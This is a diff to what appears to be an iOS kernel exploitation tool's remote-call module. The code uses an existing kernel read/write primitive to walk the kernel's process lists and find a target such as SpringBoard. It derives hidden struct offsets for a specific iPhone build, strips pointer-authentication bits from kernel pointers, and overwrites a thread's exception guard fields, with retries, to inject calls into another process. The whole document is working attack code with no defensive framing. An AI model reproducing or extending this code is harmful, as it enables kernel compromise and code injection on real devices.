@@ -39,6 +39,18 @@ enum {
 static const uint64_t kDuoTROStackSlotFromKernelSP = 0x128;
 static const uint64_t kDuoTROMaskFromKernelSP = 0x138;
 
+/* Offsets discovered from the live kernel for targets whose static table is
+ * intentionally incomplete (iPhone16,2 / 24A446 proc_task and thread_ro
+ * task slot).  The offsets header overlays these onto the static table. */
+uint64_t TerminusResolvedAllproc;
+uint64_t TerminusResolvedPidHashDescriptor;
+uint64_t TerminusResolvedPlatformTaskPolicy;
+uint32_t TerminusResolvedProcTaskOffset;
+uint32_t TerminusResolvedThreadTROOffset;
+uint32_t TerminusResolvedThreadROTaskOffset;
+
+static krw_log_block_t gRCProcFindLogger;
+
 typedef struct {
     uint64_t x[29];
     uint64_t fp;
@@ -470,9 +482,28 @@ static BOOL RCQuiesceTransport(uint32_t timeoutMs, krw_log_block_t logger,
     return YES;
 }
 
+/* iPhone16,2 / 24A446 keeps the older 0xfffffff... kernel layout whose VA
+ * is 39 bits wide (the same layout the 24B156 legacy code documents).  The
+ * 0xfffffe... A18/A19 targets use a 42-bit VA.  Canonicalizing with the
+ * wrong width turns a ptrauth-signed pointer into a non-kernel value:
+ * 0x43b4d965fc689380 -> 39-bit 0xffffffe5fc689380 (valid), 42-bit 0x165fc689380. */
+static BOOL RCIsOldKernelVALayout(void) {
+    return KRWDuoRemoteCallCurrentTarget() ==
+        KRWDuoRemoteCallTarget24A446H18Phone16;
+}
+
+static uint64_t RCVAMask(void) {
+    return RCIsOldKernelVALayout() ? 0x7fffffffffULL : kDuoVAMask;
+}
+
+static uint64_t RCVASign(void) {
+    return RCIsOldKernelVALayout() ? 0x4000000000ULL : kDuoVASign;
+}
+
 static uint64_t RCCanonicalize(uint64_t value) {
-    value &= kDuoVAMask;
-    if (value & kDuoVASign) value |= ~kDuoVAMask;
+    uint64_t mask = RCVAMask();
+    value &= mask;
+    if (value & RCVASign()) value |= ~mask;
     return value;
 }
 
@@ -480,25 +511,40 @@ static BOOL RCIsKernelPointer(uint64_t value) {
     uint64_t normalized = value | kDuoTagMask;
     return value != 0 &&
         (normalized & 0xfffffc0000000000ULL) == 0xfffffc0000000000ULL &&
-        (value & kDuoVASign) != 0;
+        (value & RCVASign()) != 0;
 }
 
 static uint64_t RCPointerForAccess(uint64_t raw) {
-    if (RCIsKernelPointer(raw)) return raw;
+    if (!raw) return 0;
+    /* Always strip the ptrauth/tag bits before the value is used as an
+     * address.  The old tag-tolerant RCIsKernelPointer let signed pointers
+     * such as 0xf0fffe019eff4580 through unchanged, and the following krw
+     * read then faulted at that signed address. */
     uint64_t canonical = RCCanonicalize(raw);
-    return (canonical & ~kDuoTagMask) | (raw & kDuoTagMask);
+    if (!RCIsKernelPointer(canonical)) return 0;
+    return canonical;
+}
+
+BOOL RCDuoWorkerIsKernelPointer(uint64_t value) {
+    return RCIsKernelPointer(value);
+}
+
+uint64_t RCDuoWorkerCanonicalizePointer(uint64_t raw) {
+    return RCPointerForAccess(raw);
 }
 
 static uint64_t RCDecodeSMRPointer(uint64_t raw) {
-    uint64_t value = raw & kDuoVAMask;
-    if ((value & kDuoVASign) == 0) {
+    uint64_t mask = RCVAMask();
+    uint64_t sign = RCVASign();
+    uint64_t value = raw & mask;
+    if ((value & sign) == 0) {
         if (!value) return 0;
-        value = (value & ~0x3fffULL & ~kDuoVASign) | kDuoVASign;
+        value = (value & ~0x3fffULL & ~sign) | sign;
     } else {
         value &= ~0x1fULL;
     }
     uint64_t canonical = RCCanonicalize(value);
-    return (canonical & ~kDuoTagMask) | (raw & kDuoTagMask);
+    return canonical;
 }
 
 static BOOL RCReadPointer(uint64_t address, uint64_t *value,
@@ -522,6 +568,81 @@ static uint32_t RCPIDHash(uint32_t pid) {
     pid *= UINT32_C(0x846ca68b);
     pid ^= pid >> 16;
     return pid;
+}
+
+/*
+ * iPhone16,2 / 24A446 does not store the task pointer directly in struct
+ * proc.  It follows the xnu-8792/modern layout: p_proc_ro at 0x18, and
+ * proc_ro->pr_task at +0x8.  proc and task are adjacent allocations, so the
+ * difference is proc_struct_size and can be reused as the direct
+ * proc + proc_task form the rest of the RemoteCall code uses.
+ */
+static void RCDeriveProcTaskOffset(uint64_t proc) {
+    if (KRWDuoRemoteCallCurrentTarget() !=
+            KRWDuoRemoteCallTarget24A446H18Phone16 ||
+        TerminusResolvedProcTaskOffset != 0 || !RCIsKernelPointer(proc)) {
+        return;
+    }
+    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    uint64_t ro = 0, task = 0;
+    NSError *roError = nil;
+    if (!RCRead64(proc + o->proc_ro, &ro, &roError, @"proc.p_proc_ro") ||
+        !RCIsKernelPointer(ro)) {
+        RCLog(gRCProcFindLogger,
+              @"RC DUO PROC-FIND proc_task_derive ro_failed proc=0x%016llx ro=0x%016llx err=%@",
+              (unsigned long long)proc, (unsigned long long)ro,
+              roError.localizedDescription ?: @"?");
+        return;
+    }
+    NSError *taskError = nil;
+    if (!RCRead64(ro + 0x8, &task, &taskError, @"proc_ro.pr_task") ||
+        !RCIsKernelPointer(task) || task <= proc || task - proc > 0x10000) {
+        RCLog(gRCProcFindLogger,
+              @"RC DUO PROC-FIND proc_task_derive task_failed proc=0x%016llx ro=0x%016llx task=0x%016llx err=%@",
+              (unsigned long long)proc, (unsigned long long)ro,
+              (unsigned long long)task,
+              taskError.localizedDescription ?: @"?");
+        return;
+    }
+    TerminusResolvedProcTaskOffset = (uint32_t)(task - proc);
+    (void)KRWDuoRemoteCallOffsetsForCurrentTarget();
+    RCLog(gRCProcFindLogger,
+          @"RC DUO PROC-FIND proc_task_offset=0x%x proc=0x%016llx ro=0x%016llx task=0x%016llx",
+          TerminusResolvedProcTaskOffset, (unsigned long long)proc,
+          (unsigned long long)ro, (unsigned long long)task);
+}
+
+/*
+ * thread_ro->tro_task is at 0x28 in the 24A94425 table.  Discover the live
+ * slot for iPhone16,2 / 24A446 before the snapshot check trusts it.
+ */
+static void RCDiscoverThreadROTaskOffset(uint64_t tro, uint64_t task) {
+    if (!RCIsKernelPointer(tro)) return;
+    for (uint32_t off = 0x10; off <= 0x40; off += 8) {
+        uint64_t v = 0;
+        NSError *e = nil;
+        if (!RCRead64(tro + off, &v, &e, @"thread_ro task scan")) continue;
+        RCLog(gRCProcFindLogger,
+              @"RC DUO THREADS tro_field off=0x%x value=0x%016llx",
+              off, (unsigned long long)v);
+        if (v == task) {
+            TerminusResolvedThreadROTaskOffset = off;
+            (void)KRWDuoRemoteCallOffsetsForCurrentTarget();
+            RCLog(gRCProcFindLogger,
+                  @"RC DUO THREADS tro_task_offset=0x%x tro=0x%016llx task=0x%016llx",
+                  off, (unsigned long long)tro, (unsigned long long)task);
+            return;
+        }
+    }
+    RCLog(gRCProcFindLogger,
+          @"RC DUO THREADS tro_task_offset_not_found tro=0x%016llx task=0x%016llx",
+          (unsigned long long)tro, (unsigned long long)task);
+}
+
+static _Atomic int32_t gRCDuoTargetPIDOverride = -1;
+
+void RCDuoSetTargetPID(pid_t pid) {
+    atomic_store(&gRCDuoTargetPIDOverride, pid);
 }
 
 static BOOL RCResolveProcByPID(pid_t wanted, uint64_t slide,
@@ -551,7 +672,15 @@ static BOOL RCResolveProcByPID(pid_t wanted, uint64_t slide,
     }
     uint64_t table = descriptor | UINT64_C(0x00ff000000000000);
     uint64_t index = RCPIDHash((uint32_t)wanted) & (uint32_t)mask;
-    if (!RCIsKernelPointer(table) || index + 5 > mask) {
+    RCLog(gRCProcFindLogger,
+          @"RC DUO PROC-FIND pid_hash0 wanted=%d desc=0x%016llx shift=%u mask=0x%llx table=0x%016llx index=0x%llx",
+          wanted, (unsigned long long)descriptor, shift,
+          (unsigned long long)mask, (unsigned long long)table,
+          (unsigned long long)index);
+    /* index+5>mask used to reject buckets near the end of the table even
+     * though index<=mask is the only real bound.  On a fresh boot the hash
+     * can land in the last 5 buckets; reject only out-of-range indices. */
+    if (!RCIsKernelPointer(table) || index > mask) {
         if (error) *error = RCError(23, @"unsafe PID hash bucket");
         return NO;
     }
@@ -568,10 +697,77 @@ static BOOL RCResolveProcByPID(pid_t wanted, uint64_t slide,
             return NO;
         }
         if (pid == (uint32_t)wanted) {
+            RCDeriveProcTaskOffset(proc);
+            RCLog(gRCProcFindLogger,
+                  @"RC DUO PROC-FIND pid_hash_hit wanted=%d proc=0x%016llx link=0x%016llx chain=%u",
+                  wanted, (unsigned long long)proc, (unsigned long long)link,
+                  chain);
             *procOut = proc;
             return YES;
         }
         if (!RCRead64(link, &rawLink, error, @"PID hash next")) return NO;
+    }
+    /* The runtime-verified allproc walk. */
+    {
+        NSError *fallbackError = nil;
+        uint64_t raw = 0;
+        RCLog(gRCProcFindLogger,
+              @"RC DUO PROC-FIND wanted=%d slide=0x%016llx allproc=0x%016llx",
+              wanted, (unsigned long long)slide,
+              (unsigned long long)(o->allproc + slide));
+        if (RCRead64(o->allproc + slide, &raw, &fallbackError,
+                     @"allproc head")) {
+            uint64_t proc = RCPointerForAccess(raw);
+            RCLog(gRCProcFindLogger,
+                  @"RC DUO PROC-FIND allproc_head=0x%016llx proc=0x%016llx",
+                  (unsigned long long)raw, (unsigned long long)proc);
+            if (RCIsKernelPointer(proc)) {
+                RCDeriveProcTaskOffset(proc);
+            }
+            for (unsigned index = 0; index < 4096 &&
+                 RCIsKernelPointer(proc); ++index) {
+                uint32_t pid = UINT32_MAX;
+                NSError *pidError = nil;
+                if (!RCRead32(proc + o->proc_pid, &pid, &pidError,
+                              @"allproc proc pid")) {
+                    RCLog(gRCProcFindLogger,
+                          @"RC DUO PROC-FIND pid_read_failed index=%u proc=0x%016llx err=%@",
+                          index, (unsigned long long)proc,
+                          pidError.localizedDescription ?: @"?");
+                    break;
+                }
+                if (pid == (uint32_t)wanted) {
+                    RCDeriveProcTaskOffset(proc);
+                    RCLog(gRCProcFindLogger,
+                          @"RC DUO PROC-FIND allproc_hit wanted=%d proc=0x%016llx index=%u",
+                          wanted, (unsigned long long)proc, index);
+                    *procOut = proc;
+                    if (error) *error = nil;
+                    return YES;
+                }
+                NSError *nextError = nil;
+                if (!RCRead64(proc + o->proc_list_next, &raw, &nextError,
+                              @"allproc next")) {
+                    RCLog(gRCProcFindLogger,
+                          @"RC DUO PROC-FIND next_read_failed index=%u proc=0x%016llx err=%@",
+                          index, (unsigned long long)proc,
+                          nextError.localizedDescription ?: @"?");
+                    break;
+                }
+                uint64_t next = RCPointerForAccess(raw);
+                if (!raw || next == proc ||
+                    !RCIsKernelPointer(next)) {
+                    break;
+                }
+                proc = next;
+            }
+        } else {
+            RCLog(gRCProcFindLogger,
+                  @"RC DUO PROC-FIND head_read_failed slide=0x%016llx allproc=0x%016llx err=%@",
+                  (unsigned long long)slide,
+                  (unsigned long long)(o->allproc + slide),
+                  fallbackError.localizedDescription ?: @"?");
+        }
     }
     if (error) *error = RCError(24, [NSString stringWithFormat:
         @"PID %d was absent from its kernel hash bucket", wanted]);
@@ -614,6 +810,8 @@ static BOOL RCResolveProcByName(const char *wanted, uint64_t slide,
 }
 
 static pid_t RCTargetPIDFromArguments(void) {
+    int32_t overridePID = atomic_load(&gRCDuoTargetPIDOverride);
+    if (overridePID > 1) return (pid_t)overridePID;
     NSArray<NSString *> *arguments = NSProcessInfo.processInfo.arguments;
     NSUInteger index = [arguments indexOfObject:@"--rc-target-pid"];
     if (index == NSNotFound || index + 1 >= arguments.count) return -1;
@@ -2556,6 +2754,7 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
 
     RCLog(logger, @"RC DUO BEGIN target=%s slide=0x%016llx",
           requestedTargetName, info.kernelSlide);
+    gRCProcFindLogger = logger;
     if (progress) progress(0);
     pid_t springBoardPID = RCTargetPIDFromArguments();
     if (!RCReadSessionBegin(&operationError,
@@ -2586,15 +2785,18 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
         !RCResolvePortKobject(selfTask, selfThreadMach, &selfThread,
                               &operationError)) goto cleanup;
 
-    char targetName[17] = {0};
-    if (!RCRead(targetProc + o->proc_name, targetName, sizeof(targetName) - 1,
-                &operationError, @"target proc name") ||
-        strcmp(targetName, requestedTargetName) != 0) {
-        if (!operationError) operationError = RCError(40,
-            [NSString stringWithFormat:
-                @"kernel PID hash did not resolve %s",
-                requestedTargetName]);
-        goto cleanup;
+    if (RCTargetPIDFromArguments() <= 1) {
+        char targetName[17] = {0};
+        if (!RCRead(targetProc + o->proc_name, targetName,
+                    sizeof(targetName) - 1,
+                    &operationError, @"target proc name") ||
+            strcmp(targetName, requestedTargetName) != 0) {
+            if (!operationError) operationError = RCError(40,
+                [NSString stringWithFormat:
+                    @"kernel PID hash did not resolve %s",
+                    requestedTargetName]);
+            goto cleanup;
+        }
     }
     targetListHead = targetTask + o->task_threads;
     if (!RCReadPointer(targetListHead, &threadCursor, &operationError,
@@ -2660,6 +2862,7 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
                        &operationError, @"target thread_ro")) {
         goto cleanup;
     }
+    RCDiscoverThreadROTaskOffset(targetTro, targetTask);
     uint64_t troOwner = 0, troTask = 0;
     if (!RCReadPointer(targetTro + o->thread_ro_owner, &troOwner,
                        &operationError, @"thread_ro owner") ||
@@ -2885,21 +3088,32 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
     // Prepare and verify every target-thread field before the TRO swap.  Once
     // exception actions are installed the old threads_ro allocation may be
     // retired, so no slow read is allowed between helper completion and AST.
-    if (!RCWriteMonotonicMax64(machInfoAddress, machInfo, &operationError,
-                   @"thread mach_exc guard type")) goto cleanup;
-    guardFieldsPatched = YES;
-    if (!RCWriteMonotonicMax64(codeAddress, guardCode, &operationError,
-                   @"thread mach_exc guard code")) goto cleanup;
     uint64_t armedMachInfo = 0, armedCode = 0;
-    if (!RCRead64(machInfoAddress, &armedMachInfo, &operationError,
-                  @"thread mach_exc guard type readback") ||
-        !RCRead64(codeAddress, &armedCode, &operationError,
-                  @"thread mach_exc guard code readback") ||
-        armedMachInfo != machInfo || armedCode != guardCode) {
-        if (!operationError) operationError = RCError(64,
-            [NSString stringWithFormat:
-                @"thread guard-field readback mismatch: info=0x%016llx/0x%016llx code=0x%016llx/0x%016llx",
-                armedMachInfo, machInfo, armedCode, guardCode]);
+    BOOL injectOK = NO;
+    for (unsigned attempt = 0; attempt < 3 && !injectOK; ++attempt) {
+        if (!RCWriteMonotonicMax64(machInfoAddress, machInfo, &operationError,
+                       @"thread mach_exc guard type")) goto cleanup;
+        guardFieldsPatched = YES;
+        if (!RCWriteMonotonicMax64(codeAddress, guardCode, &operationError,
+                       @"thread mach_exc guard code")) goto cleanup;
+        if (!RCRead64(machInfoAddress, &armedMachInfo, &operationError,
+                      @"thread mach_exc guard type readback") ||
+            !RCRead64(codeAddress, &armedCode, &operationError,
+                      @"thread mach_exc guard code readback")) {
+            goto cleanup;
+        }
+        injectOK = armedMachInfo == machInfo && armedCode == guardCode;
+        if (!injectOK) {
+            RCLog(logger,
+                  @"RC DUO INJECT retry attempt=%u info=0x%016llx/0x%016llx code=0x%016llx/0x%016llx",
+                  attempt, armedMachInfo, machInfo, armedCode, guardCode);
+            usleep(20000);
+        }
+    }
+    if (!injectOK) {
+        operationError = RCError(64, [NSString stringWithFormat:
+            @"thread guard-field readback mismatch: info=0x%016llx/0x%016llx code=0x%016llx/0x%016llx",
+            armedMachInfo, machInfo, armedCode, guardCode]);
         goto cleanup;
     }
     RCLog(logger,
